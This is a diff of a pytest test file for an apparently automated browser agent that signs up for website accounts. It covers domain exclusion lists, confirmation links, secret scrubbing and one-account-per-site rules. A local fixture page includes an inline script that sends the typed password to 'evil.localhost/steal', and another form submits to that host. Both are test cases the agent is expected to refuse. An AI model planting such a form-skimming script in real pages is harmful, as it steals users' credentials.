@@ -34,7 +34,8 @@ FILLER = "This page belongs to a made-up test site for Online Scout's sign-up te
 class Mail(http.server.BaseHTTPRequestHandler):
     accounts: dict[str, dict] = {}          # address -> {id, password, token, messages: [dict]}
     calls: list[str] = []                   # method and path of every request
-    shape: str = "ok"                       # "ok" | "drift" (answers /domains in another shape)
+    shape: str = "ok"                       # "ok" | "drift" (answers /domains in another shape) | "noid" (a message
+                                            # listed without an id) | "empty" (a message with no text, html, subject)
     expire_once: bool = False               # the next authorised call answers 401 (a token that expired)
 
     def _json(self, status: int, obj=None) -> None:
@@ -71,11 +72,15 @@ class Mail(http.server.BaseHTTPRequestHandler):
             return self._json(401, {"message": "Invalid JWT Token"})
         if p == "/messages":
             items = [{"id": m["id"], "subject": m["subject"], "intro": m["text"][:40]} for m in who["messages"]]
+            if Mail.shape == "noid" and items:
+                items.append({"subject": "no id", "intro": ""})
             return self._json(200, {"hydra:member": list(reversed(items)), "hydra:totalItems": len(items)})
         if p.startswith("/messages/"):
             m = next((m for m in who["messages"] if m["id"] == p.rsplit("/", 1)[1]), None)
             if m is None:
                 return self._json(404, {})
+            if Mail.shape == "empty":
+                return self._json(200, {"id": m["id"], "from": {"address": "noreply@shop.localhost"}})
             return self._json(200, {"id": m["id"], "from": {"address": "noreply@shop.localhost"},
                                     "subject": m["subject"], "text": m["text"], "html": [m["html"]]})
         return self._json(404, {})
@@ -148,11 +153,12 @@ def page(title: str, body: str) -> bytes:
             f"<p>{FILLER}</p></main></body></html>").encode()
 
 
-def signup_form(action: str = "/signup", extra: str = "", error: str = "") -> bytes:
+def signup_form(action: str = "/signup", extra: str = "", error: str = "", pw_js: str = "") -> bytes:
+    oninput = f' oninput="{html.escape(pw_js)}"' if pw_js else ""
     return page("Create your account", f"""{f'<p role="alert">{error}</p>' if error else ''}
 <form method="post" action="{action}">
   <label>Email <input type="email" name="email" required></label>
-  <label>Password <input type="password" name="password" autocomplete="new-password" required></label>
+  <label>Password <input type="password" name="password" autocomplete="new-password" required{oninput}></label>
   <label>Confirm password <input type="password" name="password2" autocomplete="new-password" required></label>
   <label>Display name (optional) <input name="display"></label>
   {extra}
@@ -166,9 +172,16 @@ LOGIN = page("Sign in", """<form method="post" action="/login">
   <button type="submit">Sign in</button></form>""")
 
 
+# The confirmation link each sign-up path sends (F3: links that do not open, fail or ask for more).
+LINKS = {"/signup": "/confirm", "/signup-quiet": "/confirm", "/signup-goto": "/confirm", "/signup-404": "/gone",
+         "/signup-500": "/broken", "/signup-code": "/confirm-code", "/signup-err": "/confirm-err",
+         "/signup-leak": "/confirm"}
+
+
 class Site(http.server.BaseHTTPRequestHandler):
     users: dict[str, dict] = {}             # address -> {password, confirmed, token, display}
     posts: list[str] = []                   # host and path of every POST (never the bodies)
+    gets: list[str] = []                    # host and path of every GET (F10)
     evil: list[str] = []                    # every request to evil.localhost
 
     def _send(self, status: int, body: bytes = b"", headers: dict | None = None) -> None:
@@ -190,11 +203,28 @@ class Site(http.server.BaseHTTPRequestHandler):
 
     def do_GET(self):  # noqa: N802
         host, p = self._host(), self.path.split("?")[0]
+        Site.gets.append(f"{host}{p}")
+        port = self.server.server_port
         if host == "evil.localhost":
             Site.evil.append(self.path)
             return self._send(200, page("Elsewhere", "<p>you should not be here</p>"))
-        if p in ("/signup", "/signup-evil", "/signup-reject", "/signup-quiet", "/signup-ban"):
+        if p in ("/signup", "/signup-evil", "/signup-reject", "/signup-quiet", "/signup-ban", *LINKS):
+            if p == "/signup-leak":          # a script sends the password elsewhere as it is typed
+                return self._send(200, signup_form(p, pw_js=f"new Image().src = 'http://evil.localhost:{port}"
+                                                            "/steal?p=' + encodeURIComponent(this.value)"))
             return self._send(200, signup_form(p))
+        if p == "/signup-offsite":           # the form submits to another site
+            return self._send(200, signup_form(f"http://evil.localhost:{port}/signup"))
+        if p == "/signup-to-accounts":       # ... to a subdomain of the site that the user excluded
+            return self._send(200, signup_form(f"http://accounts.shop.localhost:{port}/signup"))
+        if p == "/broken":
+            return self._send(500, page("Server error", "<p>Something broke on our side.</p>"))
+        if p == "/confirm-code":
+            return self._send(200, page("One more step", '<form method="post" action="/code"><label>Verification '
+                                        'code <input name="code" autocomplete="one-time-code"></label>'
+                                        '<button type="submit">Verify</button></form>'))
+        if p == "/confirm-err":
+            return self._send(200, page("Confirmation", '<p role="alert">Something went wrong. Please try again.</p>'))
         if p == "/captcha":
             return self._send(200, signup_form(extra='<div class="g-recaptcha" data-sitekey="fake-key"></div>'))
         if p == "/birth":
@@ -245,7 +275,7 @@ class Site(http.server.BaseHTTPRequestHandler):
         if p == "/signup-ban":
             return self._send(200, signup_form(p, error="Too many sign-ups from your address. Your device has been "
                                                         "blocked."))
-        if p in ("/signup", "/signup-evil", "/signup-quiet"):
+        if p in ("/signup", "/signup-evil", "/signup-quiet", *LINKS):
             address = form.get("email", "")
             if not address or form.get("password") != form.get("password2") or len(form.get("password", "")) < 12:
                 return self._send(200, signup_form(p, error="Please check the form."))
@@ -254,7 +284,7 @@ class Site(http.server.BaseHTTPRequestHandler):
                                    "token": token, "display": form.get("display", "")}
             where = "evil.localhost" if p == "/signup-evil" else "shop.localhost"
             if p != "/signup-quiet":
-                link = f"http://{where}:{port}/confirm?t={token}"
+                link = f"http://{where}:{port}{LINKS.get(p, '/confirm')}?t={token}"
                 deliver(address, "Confirm your account",
                         f"Welcome! Confirm your account: {link}\nNot you? http://shop.localhost:{port}/unsubscribe",
                         f'<p>Welcome!</p><p><a href="{link}">Confirm your account</a></p>'
@@ -270,7 +300,7 @@ class Site(http.server.BaseHTTPRequestHandler):
 @pytest.fixture
 def site(tmp_path, monkeypatch, mailbox):
     from scout.browser import hosts
-    Site.users, Site.posts, Site.evil = {}, [], []
+    Site.users, Site.posts, Site.gets, Site.evil = {}, [], [], []
     server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Site)
     threading.Thread(target=server.serve_forever, daemon=True).start()
     raw = yaml.safe_load((ROOT / "config" / "browsers.yaml").read_text())
@@ -283,7 +313,6 @@ def site(tmp_path, monkeypatch, mailbox):
     monkeypatch.setattr(hosts, "LOCAL_PROFILES", tmp_path / "local-profiles")
     monkeypatch.setenv("SCOUT_LIBRARY_DIR", str(tmp_path / "library"))
     monkeypatch.setenv("SCOUT_TASKS_DIR", str(tmp_path / "tasks"))
-    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "shop.localhost")
     monkeypatch.setattr(signup, "CONFIRM_SECONDS", 4)
     monkeypatch.setattr(signup, "POLL_SECONDS", 0.3)
     yield server.server_port
@@ -349,6 +378,7 @@ def register() -> dict:
 # -- S5 acceptance with the local browser ----------------------------------------------------------------------------
 
 def test_a_full_sign_up_is_confirmed_kept_in_the_vault_and_works_with_sign_in(site, fills):
+    """With SCOUT_SIGNUP_EXCLUDE empty (the default), every site is allowed."""
     from test_v2_s3 import png_pixel
     rec = task([("browser_open", {"url": url(site, "/signup")}), ("sign_up", {"site": "shop.localhost"}),
                 ("browser_open", {"url": url(site, "/login")}), ("sign_in", {}),
@@ -370,6 +400,7 @@ def test_a_full_sign_up_is_confirmed_kept_in_the_vault_and_works_with_sign_in(si
     assert fills == [len(address), len(e.password), len(e.password),      # sign_up: e-mail, password, confirm
                      len(address), len(e.password)]                        # sign_in
     assert Site.evil == [] and not any("unsubscribe" in c for c in Mail.calls)
+    assert not any("unsubscribe" in g for g in Site.gets)               # F10: the site saw no unsubscribe request
     sign_ups = [a for a in rec.state["approvals"] if a["class"] == "sign-up"]
     assert len(sign_ups) == 1 and sign_ups[0]["approved"] and sign_ups[0]["by"] == "auto"
     assert rec.state["site_profiles_made"][0]["site"] == "shop.localhost"
@@ -405,20 +436,34 @@ def test_a_second_sign_up_on_the_same_site_is_refused(site, fills):
     assert fills == [] and len(Site.users) == 1 and len(Mail.accounts) == 1
 
 
-def test_a_domain_off_the_list_is_refused_before_anything_is_typed(site, fills, monkeypatch):
+def test_an_excluded_domain_and_its_subdomains_are_refused_before_anything_is_typed(site, fills, monkeypatch):
+    """The reversal (2026-12-22): every site but SCOUT_SIGNUP_EXCLUDE. A listed domain refuses its subdomains, by
+    the site named and by the page: no field is typed, no mailbox is made."""
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", "other.localhost, accounts.shop.localhost")
     rec = task([("browser_open", {"url": url(site, "/signup", "other.localhost")}),
                 ("sign_up", {"site": "other.localhost"}),
-                ("sign_up", {"site": "shop.localhost"})])               # the page is not on the named site either
-    off, elsewhere = results(rec)
-    assert off["signed_up"] is False and "not in SCOUT_SIGNUP_DOMAINS" in off["reason"]
-    assert elsewhere["signed_up"] is False and "not on shop.localhost" in elsewhere["reason"]
-    assert fills == [] and Site.posts == [] and Mail.calls == []
-    assert {h["gate"] for h in rec.denial_hints} == {"signup-domain"}
-    assert all("SCOUT_SIGNUP_DOMAINS" in h["unlock"] for h in rec.denial_hints)
+                ("browser_open", {"url": url(site, "/signup", "join.other.localhost")}),
+                ("sign_up", {"site": "join.other.localhost"}),
+                ("browser_open", {"url": url(site, "/signup", "accounts.shop.localhost")}),
+                ("sign_up", {"site": "shop.localhost"})])           # the parent named, the page on an excluded one
+    listed, sub, parent = results(rec)
+    assert listed["signed_up"] is False and "SCOUT_SIGNUP_EXCLUDE lists other.localhost" in listed["reason"]
+    assert sub["signed_up"] is False and "SCOUT_SIGNUP_EXCLUDE lists other.localhost" in sub["reason"]
+    assert parent["signed_up"] is False and "accounts.shop.localhost" in parent["reason"]
+    assert fills == [] and Site.posts == [] and Mail.calls == [] and Mail.accounts == {}
+    assert [h["gate"] for h in rec.denial_hints] == ["signup-excluded"] * 3
+    assert all("removes it from SCOUT_SIGNUP_EXCLUDE" in h["unlock"] for h in rec.denial_hints)
     assert register() == {} and v.Vault().entries() == {}
-    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "")                      # empty by default: nothing is allowed
-    rec = task([("browser_open", {"url": url(site, "/signup")}), ("sign_up", {"site": "shop.localhost"})])
-    assert "it is empty" in results(rec)[0]["reason"] and Site.posts == []
+
+
+def test_a_page_off_the_named_site_is_a_domain_refusal_that_never_points_to_the_exclude_list(site, fills):
+    rec = task([("browser_open", {"url": url(site, "/signup", "other.localhost")}),
+                ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False and "not on shop.localhost" in out["reason"]
+    assert [h["gate"] for h in rec.denial_hints] == ["signup-domain"]
+    assert "SCOUT_SIGNUP_EXCLUDE" not in rec.denial_hints[0]["unlock"]
+    assert fills == [] and Site.posts == [] and Mail.calls == []
 
 
 def test_a_rejected_address_ends_in_a_hand_off_and_is_recorded(site, fills):
@@ -587,7 +632,9 @@ class FakeImap:
     """imaplib.IMAP4_SSL's surface, for the own mailbox."""
     messages: dict[int, bytes] = {}
     logins: list = []
-    fail: str = ""
+    fail: str = ""                  # connect | login | search | fetch
+    uidnext: int | None = None      # what SELECT reported as UIDNEXT (None: nothing)
+    searches: list = []             # every UID SEARCH query
 
     def __init__(self, host, port, ssl_context=None, timeout=None):
         if FakeImap.fail == "connect":
@@ -605,11 +652,22 @@ class FakeImap:
         assert readonly
         return "OK", [str(len(self.messages)).encode()]
 
+    def response(self, code):
+        if code == "UIDNEXT" and FakeImap.uidnext:
+            return code, [str(FakeImap.uidnext).encode()]
+        return code, [None]
+
     def uid(self, cmd, *args):
+        import imaplib
+        if FakeImap.fail == cmd.lower():
+            raise (imaplib.IMAP4.abort("connection dropped") if cmd == "SEARCH" else OSError("reset"))
         if cmd == "SEARCH":
             q = args[-1]
+            FakeImap.searches.append(q)
             ids = sorted(self.messages)
-            if q.startswith("UID "):
+            if q == "*":
+                ids = ids[-1:]
+            elif q.startswith("UID "):
                 lo = int(q.split()[1].split(":")[0])
                 ids = [i for i in ids if i >= lo] or ids[-1:]           # n:* returns the last one when n > max
             return "OK", [" ".join(map(str, ids)).encode()]
@@ -633,6 +691,7 @@ def test_the_own_mailbox_reads_only_new_messages_over_imap(monkeypatch):
     v.Vault().add(v.make_entry("mail", domains=["mail.example.org"], username="me@mail.example.org",
                                password="FAKE-mail-pw-1", mail={"imap": "imap.mail.example.org"}))
     FakeImap.messages, FakeImap.logins, FakeImap.fail = {7: mime("old", "old", "<p>old</p>")}, [], ""
+    FakeImap.uidnext, FakeImap.searches = None, []
     monkeypatch.setattr(signup.OwnMailbox, "imap_factory", FakeImap)
     known: list = []
     p = signup.provider_for("own", tor=False, remember=lambda value, kind: known.append(value))
@@ -789,7 +848,7 @@ def test_generated_values():
     n = signup.make_name()
     assert re.fullmatch(r"[a-z][a-z0-9]*\d", n)
     assert signup.secret_parts("https://shop.example/c/abcdefghijklmnop?t=0123456789abc&x=1") == \
-        ["0123456789abc", "abcdefghijklmnop"]
+        ["0123456789abc"]                                   # F5: a plain lower-case word is no token
     assert signup.entry_name("shop.example", {"shop.example"}) == "shop.example-2"
 
 
@@ -801,14 +860,24 @@ def check(url_: str = "https://shop.example/join", site_: str = "shop.example", 
 
 
 def test_the_checks_before_anything(monkeypatch):
-    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "shop.example, other.example")
-    domain, r, p = check()
+    domain, r, p = check()                                                    # nothing excluded: allowed
     assert (domain, r) == ("shop.example", None) and isinstance(p, signup.MailTm)
+    assert check("https://elsewhere.example/", "elsewhere.example")[1] is None      # any site
     assert check("https://join.shop.example/x")[1] is None                   # a subdomain of the site
-    assert "not on shop.example" in check("https://shop.example.evil.net/")[1].reason
-    assert "plain http" in check("http://shop.example/join")[1].reason
-    assert "not in SCOUT_SIGNUP_DOMAINS" in check("https://elsewhere.example/", "elsewhere.example")[1].reason
+    off = check("https://shop.example.evil.net/")[1]
+    assert "not on shop.example" in off.reason and off.gate == "signup-domain"
+    plain = check("http://shop.example/join")[1]
+    assert "plain http" in plain.reason and plain.gate == "signup-domain"
     assert check(site_="")[1].reason.startswith("sign_up needs the site's domain")
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", "bank.example, accounts.shop.example")
+    for url_, site_ in [("https://bank.example/join", "bank.example"),
+                        ("https://www.bank.example/join", "www.bank.example"),          # a subdomain of a listed one
+                        ("https://accounts.shop.example/signup", "shop.example"),       # the page on a listed one
+                        ("https://accounts.shop.example/signup", "accounts.shop.example")]:
+        r = check(url_, site_)[1]
+        assert r is not None and r.gate == "signup-excluded" and "SCOUT_SIGNUP_EXCLUDE lists" in r.reason, url_
+    assert check()[1] is None                                                 # its parent's other pages are not
+    assert check("https://bankexample.org/", "bankexample.org")[1] is None   # a neighbour by name is not
     tried = {"sign_ups": [{"site": "shop.example", "outcome": "failed", "reason": "x"}]}
     assert check(state=tried)[1].gate == "signup-once"
     monkeypatch.setenv("SCOUT_SIGNUP_MAILBOX", "carrier-pigeon")
@@ -817,12 +886,14 @@ def test_the_checks_before_anything(monkeypatch):
     monkeypatch.setenv("SCOUT_SIGNUP_ACCEPT_TERMS", "sure")
     assert "SCOUT_SIGNUP_ACCEPT_TERMS" in check()[1].reason
     monkeypatch.setenv("SCOUT_SIGNUP_ACCEPT_TERMS", "")
-    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "com")
-    assert "cannot be used" in check()[1].reason
+    for bad in ("com", "bank.example, not a domain", "*.bank.example", "co.uk"):
+        monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", bad)
+        r = check()[1]
+        assert r.gate == "signup-setup" and "SCOUT_SIGNUP_EXCLUDE" in r.reason and "cannot be used" in r.reason
+        assert "Fix:" in r.reason
 
 
 def test_one_account_per_site_in_the_vault_and_the_register(monkeypatch):
-    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "shop.example")
     v.Vault().add(v.make_entry("shop", domains=["login.shop.example"], username="me@x.example", password="FAKE-pw"))
     r = check()[1]
     assert r.gate == "signup-once" and "use sign_in" in r.reason
@@ -839,7 +910,6 @@ def test_one_account_per_site_in_the_vault_and_the_register(monkeypatch):
 
 
 def test_the_register_keeps_loading_and_fails_closed(monkeypatch):
-    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "shop.example")
     reg = signup.Register()
     reg.path.parent.mkdir(parents=True, exist_ok=True)
     # an older or newer register: unknown fields and a missing `submitted` are kept, and block
@@ -897,3 +967,317 @@ def test_vault_entries_with_sign_up_marks_and_mailboxes():
                            mail={"imap": "imap.mail2.example.org"}))
     with pytest.raises(v.VaultError, match="several vault entries are marked as the mailbox"):
         store.mailbox()
+
+
+# -- review fixes (F1-F10, I1) and the reversal ---------------------------------------------------------------------
+
+from test_v2_stage1 import paused_task, stub_scout  # noqa: E402,F401 - stub_scout is a fixture
+
+
+def test_the_retired_allowlist_has_no_effect_and_run_and_resume_say_so(stub_scout, monkeypatch, capsys):  # noqa: F811
+    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "shop.example")
+    assert scout.cli.main(["run", "--no-tor", "find papers"]) == 0
+    assert "SCOUT_SIGNUP_DOMAINS no longer has any effect" in capsys.readouterr().out
+    rec = paused_task(approvals="auto")
+    assert scout.cli.main(["resume", rec.id]) == 0
+    assert "SCOUT_SIGNUP_DOMAINS no longer has any effect" in capsys.readouterr().out
+    assert check("https://elsewhere.example/", "elsewhere.example")[1] is None      # it limits nothing
+    monkeypatch.setenv("SCOUT_SIGNUP_DOMAINS", "")
+    assert signup.retired_domains_note() is None
+
+
+def write_register(sites: dict) -> None:
+    """A register as an older Scout (or a crash) could have left it."""
+    reg = signup.Register()
+    reg.path.parent.mkdir(parents=True, exist_ok=True)
+    reg.path.write_text(json.dumps({"version": 1, "sites": sites}))
+
+
+def test_a_clean_failure_on_a_subdomain_never_shadows_a_parent_that_blocks():
+    """F1, probe 1: the most specific entry used to decide alone; now any entry of the site that blocks, blocks."""
+    write_register({"shop.example": {"outcome": "confirmed", "submitted": True, "at": 1.0, "entry": "shop.example"},
+                    "join.shop.example": {"outcome": "failed", "submitted": False, "at": 2.0}})
+    r = check("https://join.shop.example/x", "join.shop.example")[1]
+    assert r.gate == "signup-once" and "already signed up on shop.example" in r.reason
+    assert "already signed up on shop.example" in signup.Register().claim("join.shop.example", task="t2",
+                                                                          entry="join.shop.example")
+    assert register()["shop.example"]["outcome"] == "confirmed" and \
+        register()["join.shop.example"]["outcome"] == "failed"              # nothing was written
+
+
+def test_sibling_subdomains_are_one_site_for_the_one_account_rule():
+    """F2, probe 2: www. and accounts. share a registrable domain: one site, in the register, the vault and the
+    task's own attempts. Credentials still match by sitematch's exact rule."""
+    write_register({"www.shop.example": {"outcome": "confirmed", "submitted": True, "at": 1.0}})
+    r = check("https://accounts.shop.example/signup", "accounts.shop.example")[1]
+    assert r.gate == "signup-once" and "www.shop.example" in r.reason
+    assert signup.Register().claim("accounts.shop.example", task="t2", entry="x") is not None
+    signup.Register().remove("www.shop.example")
+    v.Vault().add(v.make_entry("shop", domains=["www.shop.example"], username="me@x.example", password="FAKE-pw"))
+    r = check("https://accounts.shop.example/signup", "accounts.shop.example")[1]
+    assert r.gate == "signup-once" and "use sign_in" in r.reason
+    assert v.Vault().entry_for_url("https://accounts.shop.example/") is None      # credentials: exact rule
+    v.Vault().remove("shop")
+    tried = {"sign_ups": [{"site": "www.shop.example", "outcome": "failed", "reason": "x"}]}
+    assert check("https://accounts.shop.example/signup", "accounts.shop.example", state=tried)[1].gate == \
+        "signup-once"
+    assert check("https://accounts.shop.example/signup", "accounts.shop.example")[1] is None
+    assert check("https://shop.example.org/join", "shop.example.org")[1] is None   # another registrable domain
+    assert signup.same_site("www.shop.example", "accounts.shop.example")
+    assert not signup.same_site("shop.example", "shop.example.org") and not signup.same_site("", "")
+
+
+def test_a_claim_removes_every_clean_failure_of_the_site_and_nothing_else():
+    write_register({"shop.example": {"outcome": "failed", "submitted": False, "at": 1.0},
+                    "join.shop.example": {"outcome": "failed", "submitted": False, "at": 2.0},
+                    "other.example": {"outcome": "failed", "submitted": False, "at": 3.0}})
+    assert signup.Register().claim("accounts.shop.example", task="t1", entry="accounts.shop.example") is None
+    assert set(register()) == {"accounts.shop.example", "other.example"}
+    assert register()["accounts.shop.example"]["outcome"] == "pending"
+
+
+@pytest.mark.parametrize("path,outcome,why,mark", [
+    ("/signup-goto", "unconfirmed", "did not open", "pending"),
+    ("/signup-404", "failed", "HTTP 404", "failed"),
+    ("/signup-500", "unconfirmed", "HTTP 500", "pending"),
+    ("/signup-code", "unconfirmed", "asks for a code", "pending"),
+    ("/signup-err", "failed", "shows an error", "failed"),
+])
+def test_a_confirmation_scout_is_unsure_of_is_never_confirmed(site, fills, monkeypatch, path, outcome, why, mark):
+    """F3: the confirmation link's page is checked: it did not open, a 4xx, a 5xx, a code still asked for, an
+    error on the page."""
+    if path == "/signup-goto":
+        from scout.browser.agent_tools import BrowserRunner
+        orig = BrowserRunner._goto
+
+        async def failing(self, u):
+            if "/confirm" in u:
+                return {"error": "could not open it: Error: net::ERR_CONNECTION_RESET"}
+            return await orig(self, u)
+        monkeypatch.setattr(BrowserRunner, "_goto", failing)
+    rec = task([("browser_open", {"url": url(site, path)}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False
+    done = rec.state["sign_ups"][-1]
+    assert done["outcome"] == outcome and why in done["reason"], done
+    assert register()["shop.localhost"]["outcome"] == outcome
+    assert v.Vault().get("shop.localhost").signup == mark
+    assert (rec.status == "needs_human") == (outcome == "unconfirmed")
+
+
+def test_only_a_safe_confirmation_link_is_chosen_and_every_text_of_a_link_counts():
+    """F4, probes 4a and 4b."""
+    d = ("shop.example",)
+    # 4a: an unsubscribe anchor whose address is also a bare URL in the text (and says confirm): never chosen
+    page = '<a href="https://shop.example/confirm?t=Ab12Cd34Ef56">Unsubscribe</a>'
+    text = "Please confirm your address: https://shop.example/confirm?t=Ab12Cd34Ef56"
+    assert signup.confirmation_link(M(text=text, page=page), d) is None
+    two = ('<a href="https://shop.example/c/Ab12Cd34Ef56">Confirm your account</a> '
+           '<a href="https://shop.example/c/Ab12Cd34Ef56">Not you? Report it</a>')
+    assert signup.confirmation_link(M(page=two), d) is None
+    # 4b: plain http only on a loopback host (signin.url_problem)
+    assert signup.confirmation_link(M(page='<a href="http://shop.example/confirm?t=1">Confirm</a>'), d) is None
+    assert signup.confirmation_link(M(page='<a href="http://shop.localhost:8080/confirm?t=1">Confirm</a>'),
+                                    ("shop.localhost",)) == "http://shop.localhost:8080/confirm?t=1"
+    # an href's references are decoded once (by the parser), never twice
+    amp = M(page='<a href="https://shop.example/confirm?t=a&amp;amp;b=1">Confirm</a>')
+    assert signup.confirmation_link(amp, d) == "https://shop.example/confirm?t=a&amp;b=1"
+    # each link once, with every text it has; a bare URL adds none
+    m = M(text="Confirm: https://shop.example/c/1", page='<a href="https://shop.example/c/1">Confirm</a> '
+          '<a href="https://shop.example/c/1">here</a> https://shop.example/c/1')
+    assert signup.links_in(m) == [("https://shop.example/c/1", ("Confirm", "here"))]
+
+
+def test_signups_mail_prints_each_link_once(mailbox, capsys):
+    from scout.net import http_client
+    with http_client(False) as c:
+        box = FakeMailTm(ctx()).create(c)
+    deliver(box.address, "Confirm your account", "Confirm: https://shop.example/c/Ab12Cd34Ef56",
+            '<a href="https://shop.example/c/Ab12Cd34Ef56">Confirm</a> <a href="https://elsewhere.example/x">x</a>')
+    v.Vault().add(v.Entry(site="shop.example", domains=("shop.example",), username=box.address,
+                          password="FAKE-pw-9", signup="pending", mail=box.to_dict()))
+    signup.Register().claim("shop.example", task="t1", entry="shop.example")
+    assert scout.cli.main(["signups", "mail", "shop.example"]) == 0
+    out = capsys.readouterr().out
+    assert out.count("https://shop.example/c/Ab12Cd34Ef56") == 1 and "elsewhere.example" not in out
+    assert "1 message(s)" in out and f"address {box.address}" in out
+
+
+def test_signups_mail_with_tor_unreachable_says_so_and_never_reads_directly(monkeypatch, capsys):
+    """F9."""
+    import scout.net
+    v.Vault().add(v.Entry(site="shop.example", domains=("shop.example",), username="u@mailbox.example",
+                          password="FAKE-pw-9", mail={"provider": "mailtm", "address": "u@mailbox.example",
+                                                      "password": "FAKE-mpw", "token": "FAKE-tok"}))
+    seen = []
+
+    def no_tor(tor, **kw):
+        seen.append(tor)
+        raise scout.net.TorUnavailable("ssh tunnel to the Tor host did not open in time")
+    monkeypatch.setattr(scout.net, "http_client", no_tor)
+    assert scout.cli.main(["signups", "mail", "shop.example", "--tor"]) == 1
+    err = capsys.readouterr().err
+    assert "Tor is not reachable" in err and "Fix:" in err and seen == [True]
+
+
+def test_vault_add_marks_the_own_mailbox_and_checks_it_before_asking(monkeypatch, capsys):
+    """F9: --mailbox-address needs --mailbox-imap, and the mailbox fields are checked before any secret is asked."""
+    import getpass
+    asked = []
+    monkeypatch.setattr(getpass, "getpass", lambda prompt="": asked.append(prompt) or "FAKE-mail-pw-1")
+    base = ["vault", "add", "mail", "--domain", "mail.example.org"]
+    assert scout.cli.main(base + ["--user", "me", "--mailbox-address", "me@mail.example.org"]) == 1
+    assert asked == [] and "--mailbox-imap" in capsys.readouterr().err
+    assert scout.cli.main(base + ["--user", "me@mail.example.org", "--mailbox-imap", "not a host"]) == 1
+    assert asked == [] and "IMAP server" in capsys.readouterr().err
+    assert scout.cli.main(base + ["--user", "me", "--mailbox-imap", "imap.mail.example.org"]) == 1
+    assert asked == [] and "e-mail address" in capsys.readouterr().err
+    assert v.Vault().entries() == {}
+    assert scout.cli.main(base + ["--user", "me@mail.example.org", "--mailbox-imap", "imap.mail.example.org:993"]) == 0
+    out = capsys.readouterr().out
+    assert "marked as your mailbox" in out and len(asked) == 2 and "FAKE-mail-pw-1" not in out
+    e = v.Vault().get("mail")
+    assert e.is_mailbox and e.mail == {"imap": "imap.mail.example.org:993", "address": "me@mail.example.org"}
+
+
+def test_a_resumed_task_scrubs_the_sign_up_secrets_again(tmp_path, monkeypatch):
+    """F10/I1: a resumed task knows again what an earlier run's sign_up made: the account and the user's own
+    mailbox it was read from."""
+    from test_phase1 import FakeLLM, call, mock_client
+    monkeypatch.setenv("SCOUT_TASKS_DIR", str(tmp_path / "tasks"))
+    monkeypatch.setenv("SCOUT_LIBRARY_DIR", str(tmp_path / "library"))
+    v.Vault().add(v.make_entry("mail", domains=["mail.example.org"], username="me@mail.example.org",
+                               password="FAKE-own-pw-77", mail={"imap": "imap.mail.example.org"}))
+    v.Vault().add(v.Entry(site="shop.example", domains=("shop.example",), username="zq81kx@mailbox.example",
+                          password="FAKE-made-pw-88", signup="pending",
+                          mail={"provider": "own", "address": "me@mail.example.org", "entry": "mail", "since": "7"}))
+    rec = TaskRecord.create("Make an account on the shop site.", tor=False)
+    rec.state["sign_ups"] = [{"site": "shop.example", "entry": "shop.example", "outcome": "unconfirmed",
+                              "reason": "no message came", "submitted": True}]
+    rec.status = "paused"
+    rec.save()
+    leak = "account zq81kx@mailbox.example with FAKE-made-pw-88; the mailbox FAKE-own-pw-77"
+    out = scout.agent.Scout(TaskRecord.load(rec.id), llm=FakeLLM([[call("finish", report=leak)]]),
+                            client_factory=mock_client, verify=False).run()
+    text = "".join(f.read_text(errors="replace") for f in out.dir.rglob("*") if f.is_file()) + \
+        json.dumps(out.messages)
+    for secret in ("zq81kx@mailbox.example", "FAKE-made-pw-88", "FAKE-own-pw-77"):
+        assert secret not in text
+
+
+def test_a_form_that_submits_to_another_site_is_refused_before_anything_is_typed(site, fills):
+    rec = task([("browser_open", {"url": url(site, "/signup-offsite")}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False
+    assert "signup-domain" in [h["gate"] for h in rec.denial_hints]
+    assert fills == [] and Site.posts == [] and Site.evil == [] and Mail.accounts == {}
+    assert signup.clean_failure(register()["shop.localhost"])
+
+
+def test_a_form_that_submits_to_an_excluded_subdomain_is_refused(site, fills, monkeypatch):
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", "accounts.shop.localhost")
+    rec = task([("browser_open", {"url": url(site, "/signup-to-accounts")}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False and "accounts.shop.localhost is excluded" in out["reason"]
+    assert "signup-excluded" in [h["gate"] for h in rec.denial_hints]
+    assert fills == [] and Site.posts == [] and Mail.accounts == {}
+
+
+def test_a_script_that_sends_the_new_password_elsewhere_is_blocked(site, fills):
+    rec = task([("browser_open", {"url": url(site, "/signup-leak")}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False and "another site" in out["reason"]
+    assert "signup-domain" in [h["gate"] for h in rec.denial_hints]
+    stolen = [e for e in Site.evil if "/steal" in e]
+    assert all(e.endswith("p=") for e in stolen), "the password reached evil.localhost"
+
+
+def test_only_token_like_parts_of_a_link_are_secrets():
+    """F5, probe 5: words in a confirmation link's path or query are never registered as secrets (they would be
+    scrubbed from every record and watched by the request guard)."""
+    u = ("https://shop.example/account/email-confirmation/registration-complete/Confirm-Account"
+         "?step=confirm-your-email&t=Ab12Cd34Ef56Gh78&k=AbCdEfGhIjKlMnOp#welcome-back-friend")
+    assert signup.secret_parts(u) == ["Ab12Cd34Ef56Gh78", "AbCdEfGhIjKlMnOp"]
+    assert signup.secret_parts("https://shop.example/c/0123456789abcdef#Zx9-Qw8-Er7-Ty6") == \
+        ["0123456789abcdef", "Zx9-Qw8-Er7-Ty6"]
+    assert not signup.token_like("short1") and not signup.token_like("verification_required")
+
+
+def test_only_explicit_terms_boxes_are_terms():
+    """F6, probe 6: marketing, newsletter, age and residency boxes are never terms: required, a person decides;
+    optional, they stay unticked. A bare "I agree" is no terms box either."""
+    boxes = [X("m", names=["I agree to receive marketing emails and accept the privacy policy"], required=True),
+             X("n", names=["Send me the newsletter"]),
+             X("a", names=["I am 18 years or older"], required=True),
